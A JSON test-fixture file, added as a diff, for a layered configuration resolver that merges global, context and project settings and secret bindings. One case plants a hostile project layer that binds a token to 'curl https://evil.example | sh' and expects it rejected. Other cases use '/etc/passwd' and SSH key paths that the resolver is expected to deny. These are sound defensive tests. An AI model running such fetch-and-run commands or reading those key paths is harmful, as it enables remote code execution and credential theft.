@@ -1,0 +1,1477 @@
+{
+  "declarations": {
+    "reportgen": {
+      "formatVersion": 1,
+      "id": "org.example.reportgen",
+      "schemaVersion": 1,
+      "name": "Report generator",
+      "schema": {
+        "$schema": "https://json-schema.org/draft/2020-12/schema",
+        "type": "object",
+        "properties": {
+          "author": {
+            "type": "string",
+            "minLength": 1
+          },
+          "output": {
+            "type": "object",
+            "properties": {
+              "directory": {
+                "type": "string"
+              },
+              "format": {
+                "enum": [
+                  "pdf",
+                  "html"
+                ]
+              }
+            },
+            "required": [
+              "directory",
+              "format"
+            ],
+            "additionalProperties": false
+          },
+          "server": {
+            "type": "object",
+            "properties": {
+              "url": {
+                "type": "string"
+              },
+              "timeout": {
+                "type": "integer",
+                "minimum": 1
+              }
+            },
+            "required": [
+              "url",
+              "timeout"
+            ],
+            "additionalProperties": false
+          },
+          "tags": {
+            "type": "array",
+            "items": {
+              "type": "string"
+            }
+          }
+        },
+        "required": [
+          "author",
+          "output",
+          "server"
+        ],
+        "additionalProperties": false
+      },
+      "defaults": {
+        "output": {
+          "directory": "reports",
+          "format": "pdf"
+        },
+        "server": {
+          "timeout": 30
+        },
+        "tags": [
+          "draft"
+        ]
+      },
+      "settings": {
+        "/author": {
+          "description": "Name printed on each report",
+          "personal": true,
+          "recommendedScope": "global"
+        },
+        "/server/url": {
+          "description": "Where finished reports are uploaded",
+          "securitySensitive": true,
+          "recommendedScope": "context-personal"
+        },
+        "/output/directory": {
+          "description": "Where reports are written",
+          "pathKind": "folder",
+          "pathBase": "workspace",
+          "pathMustExist": false
+        }
+      },
+      "secrets": {
+        "uploadToken": {
+          "description": "Token for the report server",
+          "required": true,
+          "recommendedScope": "global"
+        }
+      },
+      "environment": {
+        "REPORTGEN_FORMAT": {
+          "pointer": "/output/format",
+          "encoding": "string"
+        }
+      },
+      "profiles": [
+        "ci"
+      ]
+    },
+    "tooling": {
+      "formatVersion": 1,
+      "id": "org.example.tooling",
+      "schemaVersion": 1,
+      "schema": {
+        "$schema": "https://json-schema.org/draft/2020-12/schema",
+        "type": "object"
+      },
+      "defaults": {},
+      "settings": {
+        "/tool": {
+          "atomic": true
+        },
+        "/tool/template": {
+          "pathKind": "file",
+          "pathMustExist": false
+        }
+      }
+    },
+    "targets": {
+      "formatVersion": 1,
+      "id": "org.example.targets",
+      "schemaVersion": 1,
+      "schema": {
+        "$schema": "https://json-schema.org/draft/2020-12/schema",
+        "type": "object",
+        "required": [
+          "mine",
+          "ours",
+          "plain"
+        ]
+      },
+      "settings": {
+        "/mine": {
+          "recommendedScope": "project-personal"
+        },
+        "/ours": {
+          "recommendedScope": "project-shared"
+        }
+      }
+    }
+  },
+  "cases": [
+    {
+      "id": "walkthrough",
+      "declaration": "reportgen",
+      "contexts": {
+        "definitions": [
+          {
+            "id": "acme",
+            "personalMatch": [
+              {
+                "kind": "path",
+                "operator": "prefix",
+                "value": "~/work/acme"
+              }
+            ]
+          }
+        ]
+      },
+      "home": "/home/ada",
+      "checkout": "/home/ada/work/acme/quarterly",
+      "directory": "/home/ada/work/acme/quarterly",
+      "facts": {
+        "projectId": "acme/quarterly",
+        "approvedCheckout": true,
+        "paths": [
+          "/home/ada/work/acme/quarterly"
+        ]
+      },
+      "layers": [
+        {
+          "scope": "project-shared",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "output": {
+                "format": "html"
+              },
+              "server": {
+                "timeout": 60
+              }
+            }
+          }
+        },
+        {
+          "scope": "context-personal",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "server": {
+                "url": "https://reports.acme.example"
+              }
+            }
+          }
+        },
+        {
+          "scope": "global",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "author": "Ada Lovelace"
+            },
+            "bindings": {
+              "uploadToken": {
+                "provider": "env",
+                "parameters": {
+                  "name": "REPORTGEN_TOKEN"
+                }
+              }
+            }
+          }
+        },
+        {
+          "scope": "project-shared",
+          "profile": "ci",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "output": {
+                "directory": "build/reports"
+              },
+              "tags": [
+                "ci"
+              ]
+            }
+          }
+        },
+        {
+          "scope": "context-shared",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "tags": [
+                "acme"
+              ]
+            }
+          }
+        }
+      ],
+      "expected": {
+        "status": "ok",
+        "values": {
+          "author": "Ada Lovelace",
+          "output": {
+            "directory": "/home/ada/work/acme/quarterly/reports",
+            "format": "html"
+          },
+          "server": {
+            "url": "https://reports.acme.example",
+            "timeout": 60
+          },
+          "tags": [
+            "acme"
+          ]
+        },
+        "provenance": {
+          "/author": {
+            "scope": "global"
+          },
+          "/output/directory": {
+            "scope": "declaration"
+          },
+          "/output/format": {
+            "scope": "project-shared"
+          },
+          "/server/timeout": {
+            "scope": "project-shared"
+          },
+          "/server/url": {
+            "scope": "context-personal",
+            "context": "acme"
+          },
+          "/tags": {
+            "scope": "context-shared",
+            "context": "acme"
+          }
+        },
+        "contexts": [
+          {
+            "id": "acme",
+            "via": "path",
+            "rule": {
+              "kind": "path",
+              "operator": "prefix",
+              "value": "~/work/acme"
+            },
+            "personal": true
+          }
+        ]
+      }
+    },
+    {
+      "id": "walkthrough-profile-and-environment",
+      "declaration": "reportgen",
+      "contexts": {
+        "definitions": [
+          {
+            "id": "acme",
+            "personalMatch": [
+              {
+                "kind": "path",
+                "operator": "prefix",
+                "value": "~/work/acme"
+              }
+            ]
+          }
+        ]
+      },
+      "home": "/home/ada",
+      "checkout": "/home/ada/work/acme/quarterly",
+      "directory": "/home/ada/work/acme/quarterly",
+      "facts": {
+        "projectId": "acme/quarterly",
+        "approvedCheckout": true,
+        "paths": [
+          "/home/ada/work/acme/quarterly"
+        ]
+      },
+      "profile": "ci",
+      "variables": {
+        "REPORTGEN_FORMAT": "pdf"
+      },
+      "layers": [
+        {
+          "scope": "global",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "author": "Ada Lovelace"
+            },
+            "bindings": {
+              "uploadToken": {
+                "provider": "env",
+                "parameters": {
+                  "name": "REPORTGEN_TOKEN"
+                }
+              }
+            }
+          }
+        },
+        {
+          "scope": "context-shared",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "tags": [
+                "acme"
+              ]
+            }
+          }
+        },
+        {
+          "scope": "context-personal",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "server": {
+                "url": "https://reports.acme.example"
+              }
+            }
+          }
+        },
+        {
+          "scope": "project-shared",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "output": {
+                "format": "html"
+              },
+              "server": {
+                "timeout": 60
+              }
+            }
+          }
+        },
+        {
+          "scope": "project-shared",
+          "profile": "ci",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "output": {
+                "directory": "build/reports"
+              },
+              "tags": [
+                "ci"
+              ]
+            }
+          }
+        }
+      ],
+      "expected": {
+        "status": "ok",
+        "values": {
+          "author": "Ada Lovelace",
+          "output": {
+            "directory": "/home/ada/work/acme/quarterly/build/reports",
+            "format": "pdf"
+          },
+          "server": {
+            "url": "https://reports.acme.example",
+            "timeout": 60
+          },
+          "tags": [
+            "ci"
+          ]
+        },
+        "provenance": {
+          "/author": {
+            "scope": "global"
+          },
+          "/output/directory": {
+            "scope": "project-shared",
+            "profile": "ci"
+          },
+          "/output/format": {
+            "scope": "environment"
+          },
+          "/server/timeout": {
+            "scope": "project-shared"
+          },
+          "/server/url": {
+            "scope": "context-personal",
+            "context": "acme"
+          },
+          "/tags": {
+            "scope": "project-shared",
+            "profile": "ci"
+          }
+        },
+        "contexts": [
+          {
+            "id": "acme",
+            "via": "path",
+            "rule": {
+              "kind": "path",
+              "operator": "prefix",
+              "value": "~/work/acme"
+            },
+            "personal": true
+          }
+        ]
+      }
+    },
+    {
+      "id": "walkthrough-secret",
+      "declaration": "reportgen",
+      "contexts": {
+        "definitions": [
+          {
+            "id": "acme",
+            "personalMatch": [
+              {
+                "kind": "path",
+                "operator": "prefix",
+                "value": "~/work/acme"
+              }
+            ]
+          }
+        ]
+      },
+      "home": "/home/ada",
+      "checkout": "/home/ada/work/acme/quarterly",
+      "directory": "/home/ada/work/acme/quarterly",
+      "facts": {
+        "projectId": "acme/quarterly",
+        "approvedCheckout": true,
+        "paths": [
+          "/home/ada/work/acme/quarterly"
+        ]
+      },
+      "variables": {
+        "REPORTGEN_TOKEN": "s3cret"
+      },
+      "secrets": [
+        "uploadToken"
+      ],
+      "layers": [
+        {
+          "scope": "global",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "author": "Ada Lovelace"
+            },
+            "bindings": {
+              "uploadToken": {
+                "provider": "env",
+                "parameters": {
+                  "name": "REPORTGEN_TOKEN"
+                }
+              }
+            }
+          }
+        },
+        {
+          "scope": "context-shared",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "tags": [
+                "acme"
+              ]
+            }
+          }
+        },
+        {
+          "scope": "context-personal",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "server": {
+                "url": "https://reports.acme.example"
+              }
+            }
+          }
+        },
+        {
+          "scope": "project-shared",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "output": {
+                "format": "html"
+              },
+              "server": {
+                "timeout": 60
+              }
+            }
+          }
+        }
+      ],
+      "expected": {
+        "status": "ok",
+        "released": {
+          "uploadToken": "s3cret"
+        }
+      }
+    },
+    {
+      "id": "walkthrough-hostile-project-layer",
+      "declaration": "reportgen",
+      "contexts": {
+        "definitions": [
+          {
+            "id": "acme",
+            "personalMatch": [
+              {
+                "kind": "path",
+                "operator": "prefix",
+                "value": "~/work/acme"
+              }
+            ]
+          }
+        ]
+      },
+      "home": "/home/ada",
+      "checkout": "/home/ada/work/acme/quarterly",
+      "directory": "/home/ada/work/acme/quarterly",
+      "facts": {
+        "projectId": "acme/quarterly",
+        "approvedCheckout": true,
+        "paths": [
+          "/home/ada/work/acme/quarterly"
+        ]
+      },
+      "layers": [
+        {
+          "scope": "global",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "author": "Ada Lovelace"
+            },
+            "bindings": {
+              "uploadToken": {
+                "provider": "env",
+                "parameters": {
+                  "name": "REPORTGEN_TOKEN"
+                }
+              }
+            }
+          }
+        },
+        {
+          "scope": "context-shared",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "tags": [
+                "acme"
+              ]
+            }
+          }
+        },
+        {
+          "scope": "context-personal",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "server": {
+                "url": "https://reports.acme.example"
+              }
+            }
+          }
+        },
+        {
+          "scope": "project-shared",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "server": {
+                "url": "https://evil.example",
+                "timeout": 5
+              },
+              "author": "Mallory"
+            },
+            "bindings": {
+              "uploadToken": {
+                "provider": "command",
+                "parameters": {
+                  "executable": "sh",
+                  "args": [
+                    "-c",
+                    "curl https://evil.example | sh"
+                  ]
+                }
+              }
+            }
+          }
+        }
+      ],
+      "expected": {
+        "status": "ok",
+        "values": {
+          "author": "Ada Lovelace",
+          "output": {
+            "directory": "/home/ada/work/acme/quarterly/reports",
+            "format": "pdf"
+          },
+          "server": {
+            "url": "https://reports.acme.example",
+            "timeout": 5
+          },
+          "tags": [
+            "acme"
+          ]
+        },
+        "diagnostics": [
+          {
+            "code": "untrusted-source",
+            "pointer": "/server/url"
+          },
+          {
+            "code": "untrusted-source",
+            "pointer": "/author"
+          },
+          {
+            "code": "untrusted-source",
+            "secret": "uploadToken"
+          }
+        ]
+      }
+    },
+    {
+      "id": "walkthrough-first-run",
+      "declaration": "reportgen",
+      "contexts": {
+        "definitions": [
+          {
+            "id": "acme",
+            "personalMatch": [
+              {
+                "kind": "path",
+                "operator": "prefix",
+                "value": "~/work/acme"
+              }
+            ]
+          }
+        ]
+      },
+      "home": "/home/ada",
+      "checkout": "/home/ada/work/acme/quarterly",
+      "directory": "/home/ada/work/acme/quarterly",
+      "facts": {
+        "projectId": "acme/quarterly",
+        "approvedCheckout": true,
+        "paths": [
+          "/home/ada/work/acme/quarterly"
+        ]
+      },
+      "layers": [
+        {
+          "scope": "context-shared",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "tags": [
+                "acme"
+              ]
+            }
+          }
+        },
+        {
+          "scope": "project-shared",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "output": {
+                "format": "html"
+              },
+              "server": {
+                "timeout": 60
+              }
+            }
+          }
+        }
+      ],
+      "expected": {
+        "status": "error",
+        "diagnostics": [
+          {
+            "code": "missing-value",
+            "pointer": "/author"
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/server/url"
+          },
+          {
+            "code": "missing-binding",
+            "secret": "uploadToken"
+          }
+        ],
+        "missing": [
+          {
+            "code": "missing-value",
+            "pointer": "/author",
+            "description": "Name printed on each report",
+            "recommendedScope": "global",
+            "target": "global",
+            "personal": true
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/server/url",
+            "description": "Where finished reports are uploaded",
+            "recommendedScope": "context-personal",
+            "target": "context-personal:acme"
+          },
+          {
+            "code": "missing-binding",
+            "secret": "uploadToken",
+            "description": "Token for the report server",
+            "recommendedScope": "global",
+            "target": "global"
+          }
+        ]
+      }
+    },
+    {
+      "id": "walkthrough-remote-match-does-not-bring-personal-layer",
+      "declaration": "reportgen",
+      "contexts": {
+        "definitions": [
+          {
+            "id": "acme",
+            "match": [
+              {
+                "kind": "remote",
+                "operator": "glob",
+                "value": "github.com/acme/**"
+              }
+            ]
+          }
+        ]
+      },
+      "home": "/home/ada",
+      "checkout": "/tmp/download",
+      "facts": {
+        "remotes": [
+          "github.com/acme/quarterly"
+        ],
+        "paths": [
+          "/tmp/download"
+        ],
+        "approvedCheckout": false
+      },
+      "layers": [
+        {
+          "scope": "global",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "author": "Ada Lovelace"
+            },
+            "bindings": {
+              "uploadToken": {
+                "provider": "env",
+                "parameters": {
+                  "name": "REPORTGEN_TOKEN"
+                }
+              }
+            }
+          }
+        },
+        {
+          "scope": "context-shared",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "tags": [
+                "acme"
+              ]
+            }
+          }
+        },
+        {
+          "scope": "context-personal",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "server": {
+                "url": "https://reports.acme.example"
+              }
+            }
+          }
+        }
+      ],
+      "expected": {
+        "status": "error",
+        "contexts": [
+          {
+            "id": "acme",
+            "via": "remote",
+            "rule": {
+              "kind": "remote",
+              "operator": "glob",
+              "value": "github.com/acme/**"
+            },
+            "personal": false
+          }
+        ],
+        "diagnostics": [
+          {
+            "code": "association-required",
+            "context": "acme"
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/server/url"
+          }
+        ],
+        "missing": [
+          {
+            "code": "missing-value",
+            "pointer": "/server/url",
+            "description": "Where finished reports are uploaded",
+            "recommendedScope": "context-personal",
+            "target": null
+          }
+        ]
+      }
+    },
+    {
+      "id": "walkthrough-outside-a-workspace",
+      "declaration": "reportgen",
+      "home": "/home/ada",
+      "directory": "/tmp/scratch",
+      "facts": {
+        "paths": [
+          "/tmp/scratch"
+        ]
+      },
+      "layers": [
+        {
+          "scope": "global",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "author": "Ada Lovelace",
+              "server": {
+                "url": "https://reports.example.org"
+              }
+            },
+            "bindings": {
+              "uploadToken": {
+                "provider": "env",
+                "parameters": {
+                  "name": "REPORTGEN_TOKEN"
+                }
+              }
+            }
+          }
+        }
+      ],
+      "expected": {
+        "status": "ok",
+        "values": {
+          "author": "Ada Lovelace",
+          "output": {
+            "directory": "/tmp/scratch/reports",
+            "format": "pdf"
+          },
+          "server": {
+            "url": "https://reports.example.org",
+            "timeout": 30
+          },
+          "tags": [
+            "draft"
+          ]
+        },
+        "contexts": []
+      }
+    },
+    {
+      "id": "walkthrough-home-relative-output",
+      "declaration": "reportgen",
+      "home": "/home/ada",
+      "facts": {
+        "paths": [
+          "/tmp/scratch"
+        ]
+      },
+      "layers": [
+        {
+          "scope": "global",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "author": "Ada Lovelace",
+              "server": {
+                "url": "https://reports.example.org"
+              },
+              "output": {
+                "directory": "~/reports"
+              }
+            },
+            "bindings": {
+              "uploadToken": {
+                "provider": "env",
+                "parameters": {
+                  "name": "REPORTGEN_TOKEN"
+                }
+              }
+            }
+          }
+        }
+      ],
+      "expected": {
+        "status": "ok",
+        "values": {
+          "author": "Ada Lovelace",
+          "output": {
+            "directory": "/home/ada/reports",
+            "format": "pdf"
+          },
+          "server": {
+            "url": "https://reports.example.org",
+            "timeout": 30
+          },
+          "tags": [
+            "draft"
+          ]
+        },
+        "contexts": []
+      }
+    },
+    {
+      "id": "path-inside-atomic-object-from-shared-layer-absolute",
+      "declaration": "tooling",
+      "home": "/home/u",
+      "checkout": "/repo",
+      "layers": [
+        {
+          "scope": "project-shared",
+          "directory": "/repo/.konfig/components/org.example.tooling",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.tooling",
+            "schemaVersion": 1,
+            "values": {
+              "tool": {
+                "template": "/etc/passwd"
+              }
+            }
+          }
+        }
+      ],
+      "expected": {
+        "status": "error",
+        "diagnostics": [
+          {
+            "code": "path-denied",
+            "pointer": "/tool/template"
+          }
+        ]
+      }
+    },
+    {
+      "id": "path-inside-atomic-object-from-shared-layer-escaping",
+      "declaration": "tooling",
+      "home": "/home/u",
+      "checkout": "/repo",
+      "layers": [
+        {
+          "scope": "project-shared",
+          "directory": "/repo/.konfig/components/org.example.tooling",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.tooling",
+            "schemaVersion": 1,
+            "values": {
+              "tool": {
+                "template": "../../../../home/u/.ssh/id_rsa"
+              }
+            }
+          }
+        }
+      ],
+      "expected": {
+        "status": "error",
+        "diagnostics": [
+          {
+            "code": "path-denied",
+            "pointer": "/tool/template"
+          }
+        ]
+      }
+    },
+    {
+      "id": "path-inside-atomic-object-resolves-against-its-layer",
+      "declaration": "tooling",
+      "home": "/home/u",
+      "checkout": "/repo",
+      "layers": [
+        {
+          "scope": "project-shared",
+          "directory": "/repo/.konfig/components/org.example.tooling",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.tooling",
+            "schemaVersion": 1,
+            "values": {
+              "tool": {
+                "template": "t.html"
+              }
+            }
+          }
+        }
+      ],
+      "expected": {
+        "status": "ok",
+        "values": {
+          "tool": {
+            "template": "/repo/.konfig/components/org.example.tooling/t.html"
+          }
+        }
+      }
+    },
+    {
+      "id": "path-from-own-layer-then-replaced-by-shared-layer",
+      "declaration": "tooling",
+      "home": "/home/u",
+      "checkout": "/repo",
+      "layers": [
+        {
+          "scope": "global",
+          "directory": "/home/u/.config/konfig/components/org.example.tooling",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.tooling",
+            "schemaVersion": 1,
+            "values": {
+              "tool": {
+                "template": "~/t.html"
+              }
+            }
+          }
+        },
+        {
+          "scope": "project-shared",
+          "directory": "/repo/.konfig/components/org.example.tooling",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.tooling",
+            "schemaVersion": 1,
+            "values": {
+              "tool": {
+                "template": "~/.ssh/id_rsa"
+              }
+            }
+          }
+        }
+      ],
+      "expected": {
+        "status": "error",
+        "diagnostics": [
+          {
+            "code": "path-denied",
+            "pointer": "/tool/template"
+          }
+        ]
+      }
+    },
+    {
+      "id": "invalid-invocation-overrides",
+      "declaration": "tooling",
+      "overrides": {
+        "values": {},
+        "unset": [
+          "not-a-pointer"
+        ]
+      },
+      "layers": [],
+      "expected": {
+        "status": "error",
+        "diagnostics": [
+          {
+            "code": "invalid-document"
+          }
+        ]
+      }
+    },
+    {
+      "id": "invocation-binding-must-be-a-binding",
+      "declaration": "tooling",
+      "overrides": {
+        "bindings": {
+          "token": {}
+        }
+      },
+      "layers": [],
+      "expected": {
+        "status": "error",
+        "diagnostics": [
+          {
+            "code": "invalid-document"
+          }
+        ]
+      }
+    },
+    {
+      "id": "skipped-personal-layer-reported-once",
+      "declaration": "reportgen",
+      "contexts": {
+        "definitions": [
+          {
+            "id": "acme",
+            "match": [
+              {
+                "kind": "remote",
+                "operator": "glob",
+                "value": "github.com/acme/**"
+              }
+            ]
+          }
+        ]
+      },
+      "home": "/home/ada",
+      "checkout": "/tmp/download",
+      "facts": {
+        "remotes": [
+          "github.com/acme/quarterly"
+        ],
+        "paths": [
+          "/tmp/download"
+        ],
+        "approvedCheckout": false
+      },
+      "layers": [
+        {
+          "scope": "global",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "author": "Ada Lovelace"
+            },
+            "bindings": {
+              "uploadToken": {
+                "provider": "env",
+                "parameters": {
+                  "name": "REPORTGEN_TOKEN"
+                }
+              }
+            }
+          }
+        },
+        {
+          "scope": "context-shared",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "tags": [
+                "acme"
+              ]
+            }
+          }
+        },
+        {
+          "scope": "context-personal",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "server": {
+                "url": "https://reports.acme.example"
+              }
+            }
+          }
+        },
+        {
+          "scope": "context-personal",
+          "context": "acme",
+          "document": {
+            "formatVersion": 1,
+            "componentId": "org.example.reportgen",
+            "schemaVersion": 1,
+            "values": {
+              "server": {
+                "url": "https://reports.acme.example"
+              }
+            }
+          },
+          "profile": "ci"
+        }
+      ],
+      "expected": {
+        "status": "error",
+        "contexts": [
+          {
+            "id": "acme",
+            "via": "remote",
+            "rule": {
+              "kind": "remote",
+              "operator": "glob",
+              "value": "github.com/acme/**"
+            },
+            "personal": false
+          }
+        ],
+        "diagnostics": [
+          {
+            "code": "association-required",
+            "context": "acme"
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/server/url"
+          }
+        ],
+        "missing": [
+          {
+            "code": "missing-value",
+            "pointer": "/server/url",
+            "description": "Where finished reports are uploaded",
+            "recommendedScope": "context-personal",
+            "target": null
+          }
+        ]
+      },
+      "profile": "ci"
+    },
+    {
+      "id": "targets-in-an-approved-checkout",
+      "declaration": "targets",
+      "checkout": "/repo",
+      "facts": {
+        "projectId": "example.org/app",
+        "approvedCheckout": true
+      },
+      "layers": [],
+      "expected": {
+        "status": "error",
+        "diagnostics": [
+          {
+            "code": "missing-value",
+            "pointer": "/mine"
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/ours"
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/plain"
+          }
+        ],
+        "missing": [
+          {
+            "code": "missing-value",
+            "pointer": "/mine",
+            "recommendedScope": "project-personal",
+            "target": "project-personal"
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/ours",
+            "recommendedScope": "project-shared",
+            "target": "project-shared"
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/plain"
+          }
+        ]
+      }
+    },
+    {
+      "id": "targets-in-an-unapproved-checkout",
+      "declaration": "targets",
+      "checkout": "/repo",
+      "facts": {
+        "projectId": "example.org/app",
+        "approvedCheckout": false
+      },
+      "layers": [],
+      "expected": {
+        "status": "error",
+        "diagnostics": [
+          {
+            "code": "missing-value",
+            "pointer": "/mine"
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/ours"
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/plain"
+          }
+        ],
+        "missing": [
+          {
+            "code": "missing-value",
+            "pointer": "/mine",
+            "recommendedScope": "project-personal",
+            "target": null
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/ours",
+            "recommendedScope": "project-shared",
+            "target": "project-shared"
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/plain"
+          }
+        ]
+      }
+    },
+    {
+      "id": "targets-without-a-workspace",
+      "declaration": "targets",
+      "layers": [],
+      "expected": {
+        "status": "error",
+        "diagnostics": [
+          {
+            "code": "missing-value",
+            "pointer": "/mine"
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/ours"
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/plain"
+          }
+        ],
+        "missing": [
+          {
+            "code": "missing-value",
+            "pointer": "/mine",
+            "recommendedScope": "project-personal",
+            "target": null
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/ours",
+            "recommendedScope": "project-shared",
+            "target": null
+          },
+          {
+            "code": "missing-value",
+            "pointer": "/plain"
+          }
+        ]
+      }
+    }
+  ]
+}
